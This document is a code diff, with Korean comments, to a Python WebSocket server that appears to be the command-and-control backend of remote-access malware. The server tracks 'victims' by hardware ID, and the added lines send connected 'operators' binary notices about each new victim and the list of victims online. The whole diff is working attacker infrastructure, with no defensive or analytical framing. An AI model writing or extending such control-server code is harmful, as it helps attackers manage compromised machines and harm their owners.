@@ -125,6 +125,16 @@ def ws_victim(ws):
         print(f"[+] Victim connected: {victim_id}")
         victims[victim_id] = ws
         
+        # 운영자에게 피해자 HWID 알림 (0x01 패킷)
+        hwid_bytes = victim_id.encode('utf-8')
+        payload = hwid_bytes
+        length = struct.pack('!I', len(payload) + 1)
+        packet = length + struct.pack('B', 0x01) + payload
+        
+        for op in list(operators):
+            try: op.send(packet)
+            except: pass
+
         while True:
             data = ws.receive()
             if data:
@@ -140,6 +150,16 @@ def ws_victim(ws):
 def ws_operator(ws):
     print("[+] Operator connected")
     operators.add(ws)
+    
+    # 새로 접속한 운영자에게 현재 접속 중인 피해자 목록 전송
+    for vid in victims.keys():
+        hwid_bytes = vid.encode('utf-8')
+        payload = hwid_bytes
+        length = struct.pack('!I', len(payload) + 1)
+        packet = length + struct.pack('B', 0x01) + payload
+        try: ws.send(packet)
+        except: pass
+
     try:
         while True:
             data = ws.receive()
